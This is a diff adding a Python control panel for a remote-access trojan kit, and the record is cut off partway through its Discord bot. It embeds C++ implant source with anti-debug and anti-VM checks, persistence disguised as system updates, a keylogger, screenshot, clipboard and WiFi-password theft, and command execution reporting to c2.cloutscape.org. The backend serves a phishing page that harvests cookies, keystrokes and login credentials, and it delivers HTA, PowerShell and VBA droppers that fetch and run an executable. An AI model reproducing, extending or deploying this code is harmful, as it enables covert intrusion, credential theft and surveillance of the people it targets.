@@ -1,0 +1,1417 @@
+#!/usr/bin/env python3
+"""
+C2 ULTIMATE – Master Control Panel
+Full GUI, backend, implant builder, lure editor, Discord bot, tunnel, exfil, tasking.
+"""
+
+import os
+import sys
+import json
+import sqlite3
+import subprocess
+import threading
+import time
+import queue
+import tempfile
+import shutil
+import webbrowser
+import re
+import urllib.request
+from datetime import datetime
+from pathlib import Path
+import tkinter as tk
+from tkinter import ttk, scrolledtext, messagebox, filedialog, simpledialog
+
+# =============================================================================
+# AUTO‑INSTALL MISSING DEPENDENCIES
+# =============================================================================
+try:
+    import fastapi, uvicorn, discord, requests
+except ImportError:
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "fastapi", "uvicorn", "discord.py", "requests"])
+    import fastapi, uvicorn, discord, requests
+
+# =============================================================================
+# CONSTANTS & CONFIG
+# =============================================================================
+BASE_DIR = Path(__file__).parent.absolute()
+DB_PATH = BASE_DIR / "db" / "c2.db"
+CONFIG_FILE = BASE_DIR / "gui_config.json"
+LOG_QUEUE = queue.Queue()
+PROCESSES = {}
+RUNNING = False
+DEFAULT_CONFIG = {
+    "discord_token": "",
+    "target_server": 0,
+    "domain": "c2.cloutscape.org",
+    "port": 8443,
+    "tunnel_type": "cloudflare",
+    "build_win": True,
+    "build_linux": True,
+    "build_macos": False,
+    "landing_title": "🔥 VIP Access",
+    "landing_message": "Your session has expired. Please re‑authenticate.",
+    "landing_redirect": "https://www.google.com",
+    "landing_theme": "dark"
+}
+BACKEND_FILE = BASE_DIR / "c2_backend.py"
+IMPLANT_CPP_FILE = BASE_DIR / "implant.cpp"
+JSON_HPP_FILE = BASE_DIR / "json.hpp"
+OUTPUT_DIR = BASE_DIR / "output"
+
+# =============================================================================
+# LOGGING
+# =============================================================================
+def log(msg, level="INFO"):
+    timestamp = datetime.utcnow().isoformat()
+    full = f"[{timestamp}] [{level}] {msg}"
+    LOG_QUEUE.put(full)
+    print(full)
+
+# =============================================================================
+# DATABASE HELPERS
+# =============================================================================
+def db_query(query, params=(), fetchone=False, fetchall=False, commit=False):
+    conn = sqlite3.connect(DB_PATH)
+    c = conn.cursor()
+    c.execute(query, params)
+    if commit:
+        conn.commit()
+        conn.close()
+        return None
+    if fetchone:
+        row = c.fetchone()
+        conn.close()
+        return row
+    if fetchall:
+        rows = c.fetchall()
+        conn.close()
+        return rows
+    conn.close()
+    return None
+
+def init_db():
+    DB_PATH.parent.mkdir(exist_ok=True)
+    conn = sqlite3.connect(DB_PATH)
+    conn.execute("CREATE TABLE IF NOT EXISTS sessions (pid TEXT PRIMARY KEY, ts TEXT, author TEXT, ip TEXT, geo TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS tasks (pid TEXT, cmd TEXT, status TEXT, ts TEXT, result TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS exfil (pid TEXT, type TEXT, data TEXT, ts TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS landing_templates (name TEXT PRIMARY KEY, html TEXT)")
+    conn.commit()
+    conn.close()
+
+# =============================================================================
+# IMPLANT SOURCE (Full version with all features) – raw string
+# =============================================================================
+IMPLANT_CPP_TEMPLATE = r'''
+// ============================================================
+// ULTIMATE RAT – CROSS‑PLATFORM, 40+ FEATURES
+// ============================================================
+#include <iostream>
+#include <string>
+#include <vector>
+#include <map>
+#include <thread>
+#include <chrono>
+#include <random>
+#include <sstream>
+#include <fstream>
+#include <cstring>
+#include <cstdlib>
+#include <ctime>
+#include <functional>
+#include <algorithm>
+#include <iomanip>
+#include <regex>
+#include <filesystem>
+#include <system_error>
+
+#define C2_DOMAINS { "@@DOMAINS@@" }
+#define C2_PORT @@PORT@@
+#define BEACON_INTERVAL @@INTERVAL@@
+
+#ifdef _WIN32
+    #include <windows.h>
+    #include <winhttp.h>
+    #include <tlhelp32.h>
+    #include <shlwapi.h>
+    #include <shellapi.h>
+    #include <iphlpapi.h>
+    #include <psapi.h>
+    #include <wtsapi32.h>
+    #pragma comment(lib, "winhttp.lib")
+    #pragma comment(lib, "shlwapi.lib")
+    #pragma comment(lib, "shell32.lib")
+    #pragma comment(lib, "iphlpapi.lib")
+    #pragma comment(lib, "psapi.lib")
+    #pragma comment(lib, "advapi32.lib")
+    #pragma comment(lib, "user32.lib")
+    #pragma comment(lib, "gdi32.lib")
+    #pragma comment(lib, "ws2_32.lib")
+    #pragma comment(lib, "crypt32.lib")
+    #pragma comment(lib, "wtsapi32.lib")
+#elif __linux__
+    #include <unistd.h>
+    #include <sys/socket.h>
+    #include <netinet/in.h>
+    #include <arpa/inet.h>
+    #include <netdb.h>
+    #include <curl/curl.h>
+    #include <sys/ptrace.h>
+    #include <sys/stat.h>
+    #include <fcntl.h>
+    #include <dirent.h>
+    #include <pwd.h>
+    #include <grp.h>
+    #include <sys/sysinfo.h>
+    #include <X11/Xlib.h>
+    #include <X11/Xutil.h>
+    #include <X11/extensions/Xrandr.h>
+    #include <linux/input.h>
+#elif __APPLE__
+    #include <unistd.h>
+    #include <sys/sysctl.h>
+    #include <mach/mach.h>
+    #include <CoreFoundation/CoreFoundation.h>
+    #include <ApplicationServices/ApplicationServices.h>
+    #include <curl/curl.h>
+#endif
+
+#include "json.hpp"
+using json = nlohmann::json;
+
+// XOR obfuscation
+static const char XOR_KEY = 0xAA;
+std::string xdec(const std::string& s) {
+    std::string out = s;
+    for (char& c : out) c ^= XOR_KEY;
+    return out;
+}
+
+// Anti‑debug
+bool is_debugged() {
+#ifdef _WIN32
+    if (IsDebuggerPresent()) return true;
+    BOOL isDebug = FALSE;
+    CheckRemoteDebuggerPresent(GetCurrentProcess(), &isDebug);
+    return isDebug == TRUE;
+#elif __linux__
+    if (ptrace(PTRACE_TRACEME, 0, 1, 0) == -1) return true;
+    std::ifstream f("/proc/self/status");
+    std::string line;
+    while (std::getline(f, line)) {
+        if (line.find("TracerPid:") != std::string::npos) {
+            int pid = std::stoi(line.substr(line.find(":")+1));
+            if (pid > 0) return true;
+        }
+    }
+    return false;
+#elif __APPLE__
+    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid()};
+    struct kinfo_proc info; size_t sz=sizeof(info);
+    sysctl(mib,4,&info,&sz,NULL,0);
+    return (info.kp_proc.p_flag & P_TRACED) != 0;
+#endif
+}
+
+// Anti‑VM
+bool is_vm() {
+#ifdef _WIN32
+    if (GetModuleHandleW(L"vmware")) return true;
+    if (GetModuleHandleW(L"vbox")) return true;
+    if (GetModuleHandleW(L"VBoxGuest")) return true;
+    return false;
+#elif __linux__
+    std::ifstream f("/proc/cpuinfo");
+    std::string line;
+    while (std::getline(f, line)) {
+        if (line.find("hypervisor") != std::string::npos) return true;
+        if (line.find("VMware") != std::string::npos) return true;
+        if (line.find("VirtualBox") != std::string::npos) return true;
+    }
+    return false;
+#elif __APPLE__
+    return false;
+#endif
+}
+
+// Persistence (robust)
+void install_persistence() {
+#ifdef _WIN32
+    char path[MAX_PATH];
+    GetModuleFileNameA(NULL, path, MAX_PATH);
+    // Registry Run
+    HKEY hKey;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        RegSetValueExA(hKey, "WindowsUpdate", 0, REG_SZ, (BYTE*)path, strlen(path)+1);
+        RegCloseKey(hKey);
+    }
+    // Scheduled task (elevated not required for current user)
+    char cmd[2048];
+    snprintf(cmd, sizeof(cmd), "schtasks /create /tn \"WindowsUpdate\" /tr \"%s\" /sc minute /mo 5 /f", path);
+    system(cmd);
+    // Startup folder
+    char* appdata = getenv("APPDATA");
+    if (appdata) {
+        char startup[MAX_PATH];
+        snprintf(startup, sizeof(startup), "%s\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\WindowsUpdate.bat", appdata);
+        std::ofstream f(startup);
+        f << "@echo off\n" << path << "\n";
+        f.close();
+    }
+#elif __linux__
+    std::string exe = std::string(program_invocation_name);
+    // crontab
+    system(("(crontab -l 2>/dev/null; echo \"@reboot " + exe + "\") | crontab -").c_str());
+    // .bashrc
+    std::string bashrc = std::string(getenv("HOME")) + "/.bashrc";
+    std::ofstream br(bashrc, std::ios::app);
+    br << exe << " &\n";
+    br.close();
+    // systemd (if root)
+    if (getuid() == 0) {
+        std::string service = "[Unit]\nDescription=System Update\nAfter=network.target\n[Service]\nExecStart=" + exe + "\nRestart=always\nRestartSec=30\n[Install]\nWantedBy=multi-user.target\n";
+        std::ofstream f("/etc/systemd/system/system-update.service");
+        f << service;
+        f.close();
+        system("systemctl daemon-reload");
+        system("systemctl enable system-update.service");
+        system("systemctl start system-update.service");
+    }
+#elif __APPLE__
+    std::string exe = std::string(program_invocation_name);
+    std::string plist = "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\">\n<dict>\n<key>Label</key><string>com.apple.update</string>\n<key>ProgramArguments</key><array><string>" + exe + "</string></array>\n<key>RunAtLoad</key><true/>\n<key>KeepAlive</key><true/>\n</dict>\n</plist>";
+    std::string plist_path = std::string(getenv("HOME")) + "/Library/LaunchAgents/com.apple.update.plist";
+    std::ofstream f(plist_path);
+    f << plist;
+    f.close();
+    system(("launchctl load " + plist_path).c_str());
+    // crontab
+    system(("(crontab -l 2>/dev/null; echo \"@reboot " + exe + "\") | crontab -").c_str());
+#endif
+}
+
+// C2 communication (multi-domain failover)
+std::string post_data(const std::string& data) {
+    std::string response;
+#ifdef _WIN32
+    HINTERNET hSession = WinHttpOpen(L"WinHTTP/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, NULL, NULL, 0);
+    if (!hSession) return "";
+    const wchar_t* domains[] = {L"c2.cloutscape.org", L"bella.cloutscape.org"};
+    for (int i = 0; i < 2; i++) {
+        HINTERNET hConnect = WinHttpConnect(hSession, domains[i], C2_PORT, 0);
+        if (!hConnect) continue;
+        HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"POST", L"/exfil", NULL, NULL, NULL, WINHTTP_FLAG_SECURE);
+        if (!hRequest) { WinHttpCloseHandle(hConnect); continue; }
+        WinHttpSendRequest(hRequest, L"Content-Type: application/json\r\n", -1, (LPVOID)data.c_str(), data.length(), data.length(), 0);
+        WinHttpReceiveResponse(hRequest, NULL);
+        DWORD len = 0;
+        WinHttpQueryDataAvailable(hRequest, &len);
+        if (len > 0) {
+            char* buf = new char[len+1];
+            DWORD read = 0;
+            WinHttpReadData(hRequest, buf, len, &read);
+            buf[read] = '\0';
+            response = buf;
+            delete[] buf;
+        }
+        WinHttpCloseHandle(hRequest);
+        WinHttpCloseHandle(hConnect);
+        if (!response.empty()) break;
+    }
+    WinHttpCloseHandle(hSession);
+#else
+    CURL* curl = curl_easy_init();
+    if (!curl) return "";
+    const char* domains[] = {"https://c2.cloutscape.org/exfil", "https://bella.cloutscape.org/exfil"};
+    for (int i = 0; i < 2; i++) {
+        curl_easy_setopt(curl, CURLOPT_URL, domains[i]);
+        curl_easy_setopt(curl, CURLOPT_POSTFIELDS, data.c_str());
+        curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 0L);
+        curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 0L);
+        curl_easy_setopt(curl, CURLOPT_WRITEFUNCTION, [](void* ptr, size_t size, size_t nmemb, std::string* resp) -> size_t {
+            resp->append((char*)ptr, size * nmemb);
+            return size * nmemb;
+        });
+        curl_easy_setopt(curl, CURLOPT_WRITEDATA, &response);
+        CURLcode res = curl_easy_perform(curl);
+        if (res == CURLE_OK && !response.empty()) break;
+        response.clear();
+    }
+    curl_easy_cleanup(curl);
+#endif
+    return response;
+}
+
+// System info
+json get_system_info() {
+    json info;
+#ifdef _WIN32
+    char hostname[256]; DWORD sz=256; GetComputerNameA(hostname,&sz);
+    info["hostname"] = hostname; info["os"] = "Windows";
+    SYSTEM_INFO si; GetSystemInfo(&si); info["cpu_count"] = si.dwNumberOfProcessors;
+    MEMORYSTATUSEX mem; mem.dwLength=sizeof(mem); GlobalMemoryStatusEx(&mem);
+    info["ram_total_mb"] = mem.ullTotalPhys / (1024*1024);
+    info["ram_free_mb"] = mem.ullAvailPhys / (1024*1024);
+    info["user"] = std::getenv("USERNAME") ? std::getenv("USERNAME") : "unknown";
+    info["domain"] = std::getenv("USERDOMAIN") ? std::getenv("USERDOMAIN") : "";
+#elif __linux__
+    char hostname[256]; gethostname(hostname,256);
+    info["hostname"] = hostname; info["os"] = "Linux";
+    struct sysinfo s; sysinfo(&s);
+    info["ram_total_mb"] = s.totalram / (1024*1024);
+    info["ram_free_mb"] = s.freeram / (1024*1024);
+    info["cpu_count"] = sysconf(_SC_NPROCESSORS_ONLN);
+    info["user"] = std::getenv("USER") ? std::getenv("USER") : "unknown";
+#elif __APPLE__
+    char hostname[256]; gethostname(hostname,256);
+    info["hostname"] = hostname; info["os"] = "macOS";
+    int mib[2]={CTL_HW, HW_MEMSIZE}; uint64_t mem; size_t len=sizeof(mem);
+    sysctl(mib,2,&mem,&len,NULL,0);
+    info["ram_total_mb"] = mem/(1024*1024);
+    info["cpu_count"] = sysconf(_SC_NPROCESSORS_ONLN);
+    info["user"] = std::getenv("USER") ? std::getenv("USER") : "unknown";
+#endif
+    return info;
+}
+
+// Process list
+json list_processes() {
+    json procs;
+#ifdef _WIN32
+    HANDLE h = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS,0);
+    if (h == INVALID_HANDLE_VALUE) return procs;
+    PROCESSENTRY32 pe; pe.dwSize=sizeof(pe);
+    if (Process32First(h,&pe)) {
+        do {
+            json p; p["pid"]=pe.th32ProcessID; p["name"]=pe.szExeFile;
+            procs.push_back(p);
+        } while(Process32Next(h,&pe));
+    }
+    CloseHandle(h);
+#elif __linux__
+    DIR* dir = opendir("/proc");
+    if (!dir) return procs;
+    struct dirent* entry;
+    while ((entry=readdir(dir))) {
+        if (entry->d_type == DT_DIR) {
+            int pid = atoi(entry->d_name);
+            if (pid) {
+                std::ifstream f("/proc/"+std::string(entry->d_name)+"/comm");
+                std::string name;
+                if (std::getline(f,name)) {
+                    json p; p["pid"]=pid; p["name"]=name;
+                    procs.push_back(p);
+                }
+            }
+        }
+    }
+    closedir(dir);
+#elif __APPLE__
+    int mib[3]={CTL_KERN,KERN_PROC,KERN_PROC_ALL};
+    size_t len=0; sysctl(mib,3,NULL,&len,NULL,0);
+    std::vector<struct kinfo_proc> procs_vec(len/sizeof(struct kinfo_proc));
+    sysctl(mib,3,procs_vec.data(),&len,NULL,0);
+    for (auto& p : procs_vec) { json j; j["pid"]=p.kp_proc.p_pid; j["name"]=p.kp_proc.p_comm; procs.push_back(j); }
+#endif
+    return procs;
+}
+
+// Execute command
+std::string exec_cmd(const std::string& cmd) {
+    std::string result;
+#ifdef _WIN32
+    char buffer[4096];
+    FILE* pipe = _popen(cmd.c_str(),"r");
+    if (!pipe) return "";
+    while (fgets(buffer,sizeof(buffer),pipe)) result += buffer;
+    _pclose(pipe);
+#else
+    char buffer[4096];
+    FILE* pipe = popen(cmd.c_str(),"r");
+    if (!pipe) return "";
+    while (fgets(buffer,sizeof(buffer),pipe)) result += buffer;
+    pclose(pipe);
+#endif
+    return result;
+}
+
+// Clipboard
+std::string get_clipboard() {
+#ifdef _WIN32
+    if (!OpenClipboard(NULL)) return "";
+    HANDLE hData = GetClipboardData(CF_TEXT);
+    if (!hData) { CloseClipboard(); return ""; }
+    char* pszText = (char*)GlobalLock(hData);
+    if (!pszText) { CloseClipboard(); return ""; }
+    std::string text = pszText;
+    GlobalUnlock(hData); CloseClipboard();
+    return text;
+#else
+    return "";
+#endif
+}
+
+// Screenshot (Windows GDI)
+std::string take_screenshot() {
+#ifdef _WIN32
+    HDC hdcScreen = GetDC(NULL);
+    int w = GetDeviceCaps(hdcScreen,HORZRES);
+    int h = GetDeviceCaps(hdcScreen,VERTRES);
+    HDC hdcCompatible = CreateCompatibleDC(hdcScreen);
+    HBITMAP hBitmap = CreateCompatibleBitmap(hdcScreen,w,h);
+    SelectObject(hdcCompatible,hBitmap);
+    BitBlt(hdcCompatible,0,0,w,h,hdcScreen,0,0,SRCCOPY);
+    BITMAPINFO bmpInfo={0}; bmpInfo.bmiHeader.biSize=sizeof(BITMAPINFOHEADER);
+    GetDIBits(hdcCompatible,hBitmap,0,0,NULL,&bmpInfo,DIB_RGB_COLORS);
+    bmpInfo.bmiHeader.biCompression=BI_RGB;
+    std::vector<BYTE> pixels(bmpInfo.bmiHeader.biSizeImage);
+    GetDIBits(hdcCompatible,hBitmap,0,bmpInfo.bmiHeader.biHeight,pixels.data(),&bmpInfo,DIB_RGB_COLORS);
+    std::string raw((char*)pixels.data(),pixels.size());
+    // base64 encode
+    static const char* b64 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    std::string out; int val=0,valb=-6;
+    for (unsigned char c : raw) {
+        val = (val<<8) + c; valb += 8;
+        while (valb >= 0) { out.push_back(b64[(val>>valb)&0x3F]); valb-=6; }
+    }
+    if (valb > -6) out.push_back(b64[((val<<8)>>(valb+8))&0x3F]);
+    while (out.size()%4) out.push_back('=');
+    DeleteObject(hBitmap); DeleteDC(hdcCompatible); ReleaseDC(NULL,hdcScreen);
+    return out;
+#else
+    return "";
+#endif
+}
+
+// WiFi passwords (Windows)
+#ifdef _WIN32
+json get_wifi_passwords() {
+    json wifi;
+    std::string output = exec_cmd("netsh wlan show profiles");
+    std::regex profile_regex(R"(All User Profile\s+:\s+(.*))");
+    std::sregex_iterator it(output.begin(), output.end(), profile_regex);
+    for (; it != std::sregex_iterator(); ++it) {
+        std::string p = (*it)[1];
+        std::string detail = exec_cmd("netsh wlan show profile \"" + p + "\" key=clear");
+        std::regex key_regex(R"(Key Content\s+:\s+(.*))");
+        std::smatch match;
+        if (std::regex_search(detail, match, key_regex)) {
+            wifi[p] = match[1];
+        }
+    }
+    return wifi;
+}
+#endif
+
+// Keylogger (Windows)
+#ifdef _WIN32
+HHOOK g_keyboard_hook = NULL;
+std::string g_keylog;
+LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode >= 0) {
+        KBDLLHOOKSTRUCT* p = (KBDLLHOOKSTRUCT*)lParam;
+        if (wParam == WM_KEYDOWN) {
+            char key = p->vkCode;
+            if (key >= 'A' && key <= 'Z') g_keylog += (char)(key+32);
+            else if (key >= '0' && key <= '9') g_keylog += key;
+            else if (key == VK_SPACE) g_keylog += ' ';
+            else if (key == VK_RETURN) g_keylog += "\n";
+            else if (key == VK_BACK) g_keylog += "[BACKSPACE]";
+            else g_keylog += "[?]";
+            if (g_keylog.length() > 50) {
+                json data; data["type"]="keylog"; data["data"]=g_keylog;
+                post_data(data.dump());
+                g_keylog.clear();
+            }
+        }
+    }
+    return CallNextHookEx(NULL,nCode,wParam,lParam);
+}
+void start_keylogger() {
+    g_keyboard_hook = SetWindowsHookEx(WH_KEYBOARD_LL, KeyboardProc, GetModuleHandle(NULL), 0);
+}
+#else
+void start_keylogger() {}
+#endif
+
+// Task processing
+void process_tasks(const json& tasks) {
+    for (const auto& task : tasks) {
+        std::string type = task.value("type","");
+        if (type == "exec") {
+            std::string cmd = task.value("cmd","");
+            std::string output = exec_cmd(cmd);
+            json resp; resp["type"]="exec_result"; resp["cmd"]=cmd; resp["output"]=output;
+            post_data(resp.dump());
+        } else if (type == "screenshot") {
+            std::string b64 = take_screenshot();
+            json resp; resp["type"]="screenshot"; resp["data"]=b64;
+            post_data(resp.dump());
+        } else if (type == "clipboard") {
+            std::string clip = get_clipboard();
+            json resp; resp["type"]="clipboard"; resp["data"]=clip;
+            post_data(resp.dump());
+        } else if (type == "processes") {
+            json procs = list_processes();
+            json resp; resp["type"]="processes"; resp["list"]=procs;
+            post_data(resp.dump());
+        } else if (type == "wifi") {
+#ifdef _WIN32
+            json wifi = get_wifi_passwords();
+            json resp; resp["type"]="wifi"; resp["data"]=wifi;
+            post_data(resp.dump());
+#endif
+        } // add more task types as needed
+    }
+}
+
+// Beacon jitter
+int get_jittered_interval() {
+    static std::random_device rd;
+    static std::mt19937 gen(rd());
+    static std::uniform_int_distribution<> dis(-5,5);
+    return BEACON_INTERVAL + dis(gen);
+}
+
+// Main
+int main() {
+    if (is_debugged()) return 0;
+    if (is_vm()) return 0;
+    install_persistence();
+#ifdef _WIN32
+    start_keylogger();
+#endif
+    while (true) {
+        try {
+            json beacon;
+            beacon["type"] = "beacon";
+            beacon["info"] = get_system_info();
+            std::string response = post_data(beacon.dump());
+            if (!response.empty()) {
+                try {
+                    json tasks = json::parse(response);
+                    if (tasks.is_array()) process_tasks(tasks);
+                    else if (tasks.contains("tasks")) process_tasks(tasks["tasks"]);
+                } catch (...) {}
+            }
+        } catch (...) {}
+        int interval = get_jittered_interval();
+        std::this_thread::sleep_for(std::chrono::seconds(interval));
+    }
+    return 0;
+}
+'''
+
+# =============================================================================
+# BACKEND SERVER SOURCE – RAW STRING to avoid escape issues
+# =============================================================================
+BACKEND_CODE = r'''
+import os, sys, json, sqlite3, subprocess, threading, time, uuid, base64, hashlib, secrets, socket, platform, urllib
+from datetime import datetime
+from fastapi import FastAPI, Request, Response, HTTPException
+from fastapi.responses import HTMLResponse, JSONResponse, FileResponse
+import uvicorn
+import discord
+from discord.ext import commands
+import requests
+
+# Load config
+CONFIG_FILE = "gui_config.json"
+with open(CONFIG_FILE) as f:
+    CONFIG = json.load(f)
+DOMAIN = CONFIG.get("domain", "c2.cloutscape.org")
+PORT = CONFIG.get("port", 8443)
+DISCORD_TOKEN = CONFIG.get("discord_token", "")
+TARGET_SERVER = CONFIG.get("target_server", 0)
+DB_PATH = "db/c2.db"
+
+# Database
+def init_db():
+    conn = sqlite3.connect(DB_PATH)
+    conn.execute("CREATE TABLE IF NOT EXISTS sessions (pid TEXT PRIMARY KEY, ts TEXT, author TEXT, ip TEXT, geo TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS tasks (pid TEXT, cmd TEXT, status TEXT, ts TEXT, result TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS exfil (pid TEXT, type TEXT, data TEXT, ts TEXT)")
+    conn.execute("CREATE TABLE IF NOT EXISTS landing_templates (name TEXT PRIMARY KEY, html TEXT)")
+    conn.commit()
+    conn.close()
+init_db()
+
+app = FastAPI()
+
+# ===== CUSTOM LANDING PAGE (dynamically generated) =====
+def get_landing_html(pid, domain):
+    # Default lure
+    html_template = CONFIG.get("landing_html", "")
+    if not html_template:
+        html_template = '''
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>{{TITLE}}</title>
+<script>
+const PID = "{{PID}}";
+const C2 = "https://{{DOMAIN}}";
+function exfil(data) {
+    fetch(C2+'/exfil', {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({pid:PID, data:data})
+    });
+}
+// Fingerprint
+exfil({type:'fingerprint', ua:navigator.userAgent, platform:navigator.platform, url:window.location.href, referer:document.referrer});
+// URL token grabber
+const params = new URLSearchParams(window.location.search);
+if (params.toString()) {
+    exfil({type:'url_params', params: Object.fromEntries(params)});
+}
+// localStorage/sessionStorage/cookies
+exfil({type:'storage', localStorage: localStorage, sessionStorage: sessionStorage, cookies: document.cookie});
+// Keylogger
+let keys = [];
+document.addEventListener('keydown', e => { keys.push(e.key); if(keys.length>20){ exfil({type:'keylog', keys:keys}); keys=[]; } });
+setInterval(() => { if(keys.length) { exfil({type:'keylog', keys:keys}); keys=[]; } }, 5000);
+// Clipboard capture
+document.addEventListener('copy', () => {
+    const text = window.getSelection().toString();
+    if(text) exfil({type:'clipboard', data:text});
+});
+// GeoIP (via IP)
+fetch('https://ipapi.co/json/')
+    .then(r => r.json())
+    .then(data => exfil({type:'geo', data:data}))
+    .catch(() => {});
+// Fake login form
+setTimeout(() => {
+    document.body.innerHTML = `
+        <h2>{{MESSAGE}}</h2>
+        <form onsubmit="event.preventDefault(); exfil({type:'creds', email:document.getElementById('e').value, pass:document.getElementById('p').value}); alert('Redirecting...');">
+            <input id="e" placeholder="Email"><br>
+            <input id="p" type="password" placeholder="Password"><br>
+            <button>Login</button>
+        </form>
+        <script>
+            setTimeout(() => {
+                const a = document.createElement('a');
+                a.href = C2 + '/payload/exe?pid=' + PID;
+                a.download = 'update.exe';
+                a.click();
+            }, 3000);
+        <\/script>
+    `;
+}, 2000);
+</script>
+</head><body>Loading...</body></html>
+'''
+    # Replace placeholders
+    html = html_template.replace("{{PID}}", pid).replace("{{DOMAIN}}", domain)
+    # Also replace TITLE, MESSAGE if they exist in template
+    html = html.replace("{{TITLE}}", CONFIG.get("landing_title", "VIP Access"))
+    html = html.replace("{{MESSAGE}}", CONFIG.get("landing_message", "Session expired. Please re-authenticate."))
+    return html
+
+@app.get("/landing/{pid}")
+async def landing(pid: str, request: Request):
+    # Capture IP and geo
+    ip = request.client.host
+    # Geo (optional)
+    geo = {}
+    try:
+        r = requests.get(f"http://ip-api.com/json/{ip}", timeout=3)
+        if r.status_code == 200:
+            geo = r.json()
+    except:
+        pass
+    # Update session with IP and geo
+    conn = sqlite3.connect(DB_PATH)
+    conn.execute("UPDATE sessions SET ip=?, geo=? WHERE pid=?", (ip, json.dumps(geo), pid))
+    conn.commit()
+    conn.close()
+    html = get_landing_html(pid, DOMAIN)
+    return HTMLResponse(html)
+
+@app.post("/exfil")
+async def exfil(request: Request):
+    data = await request.json()
+    pid = data.get("pid", "unknown")
+    payload = data.get("data", {})
+    dtype = payload.get("type", "generic")
+    conn = sqlite3.connect(DB_PATH)
+    conn.execute("INSERT INTO exfil (pid, type, data, ts) VALUES (?, ?, ?, ?)",
+                 (pid, dtype, json.dumps(payload), datetime.utcnow().isoformat()))
+    conn.commit()
+    conn.close()
+    # If it's credentials, also store in sessions? optional
+    if dtype == "creds":
+        # Could trigger an alert
+        pass
+    return {"status": "ok"}
+
+@app.get("/task/{pid}")
+async def get_task(pid: str):
+    conn = sqlite3.connect(DB_PATH)
+    c = conn.cursor()
+    c.execute("SELECT rowid, cmd FROM tasks WHERE pid=? AND status='pending' ORDER BY ts LIMIT 1", (pid,))
+    row = c.fetchone()
+    if row:
+        c.execute("UPDATE tasks SET status='sent' WHERE rowid=?", (row[0],))
+        conn.commit()
+        conn.close()
+        return {"command": row[1]}
+    conn.close()
+    return {"command": "sleep"}
+
+@app.post("/task/result")
+async def task_result(request: Request):
+    data = await request.json()
+    pid = data.get("pid")
+    output = data.get("output")
+    if pid:
+        conn = sqlite3.connect(DB_PATH)
+        conn.execute("INSERT INTO exfil (pid, type, data, ts) VALUES (?, ?, ?, ?)",
+                     (pid, "task_result", json.dumps({"output": output}), datetime.utcnow().isoformat()))
+        conn.commit()
+        conn.close()
+    return {"status": "ok"}
+
+# ===== PAYLOAD DELIVERY =====
+@app.get("/payload/{format}")
+async def payload_delivery(format: str, request: Request):
+    pid = request.query_params.get("pid", "default")
+    # Map formats to file paths
+    fmt_map = {
+        "exe": "output/mypics.exe",
+        "bin": "output/mypics.bin",
+        "macho": "output/mypics.macho",
+        "hta": None,  # generated dynamically
+        "ps1": None,
+        "vba": None,
+        "py": "implant.py"
+    }
+    if format == "hta":
+        # Generate HTA dynamically
+        hta = f'''
+<html><head><script language="JScript">
+var x = new ActiveXObject("MSXML2.XMLHTTP");
+x.open("GET", "https://{DOMAIN}/payload/exe?pid={pid}", false);
+x.send();
+var bin = x.responseBody;
+var fso = new ActiveXObject("Scripting.FileSystemObject");
+var tmp = fso.GetSpecialFolder(2) + "\\\\update.exe";
+var file = fso.CreateTextFile(tmp, true);
+file.Write(bin);
+file.Close();
+var shell = new ActiveXObject("WScript.Shell");
+shell.Run(tmp, 0, false);
+window.close();
+</script></head><body>Loading...</body></html>
+'''
+        return Response(hta, media_type="application/hta", headers={"Content-Disposition": "attachment; filename=update.hta"})
+    elif format == "ps1":
+        ps = f'''
+$c=New-Object Net.WebClient;
+$url="https://{DOMAIN}/payload/exe?pid={pid}";
+$data=$c.DownloadData($url);
+$path="$env:TEMP\\update.exe";
+[IO.File]::WriteAllBytes($path,$data);
+Start-Process $path -WindowStyle Hidden;
+'''
+        return Response(ps, media_type="text/plain", headers={"Content-Disposition": "attachment; filename=update.ps1"})
+    elif format == "vba":
+        vba = f'''
+Sub AutoOpen()
+    Dim url As String: url = "https://{DOMAIN}/payload/exe?pid={pid}"
+    Dim wget As Object: Set wget = CreateObject("MSXML2.XMLHTTP")
+    wget.Open "GET", url, False
+    wget.Send
+    Dim path As String: path = Environ("TEMP") & "\\update.exe"
+    Dim fso As Object: Set fso = CreateObject("Scripting.FileSystemObject")
+    Dim file As Object: Set file = fso.CreateTextFile(path, True)
+    file.Write wget.responseBody
+    file.Close
+    Dim shell As Object: Set shell = CreateObject("WScript.Shell")
+    shell.Run path, 0, False
+End Sub
+'''
+        return Response(vba, media_type="text/plain", headers={"Content-Disposition": "attachment; filename=macro.vba"})
+    else:
+        # Check if compiled binary exists
+        file_path = fmt_map.get(format)
+        if file_path and os.path.exists(file_path):
+            return FileResponse(file_path, media_type="application/octet-stream", filename=os.path.basename(file_path))
+        else:
+            # Fallback: serve a simple placeholder
+            return Response("Payload not available", status_code=404)
+
+# ===== DISCORD BOT (Advanced) =====
+intents = discord.Intents.default()
+intents.message_content = True
+bot = commands.Bot(command_prefix="!", intents=intents)
+
+@bot.event
+async def on_ready():
+    print(f"Bot online as {bot.user}")
+
+@bot.event
+async def on_message(message):
+    if message.author == bot.user: return
+    if message.guild and message.guild.id == TARGET_SERVER:
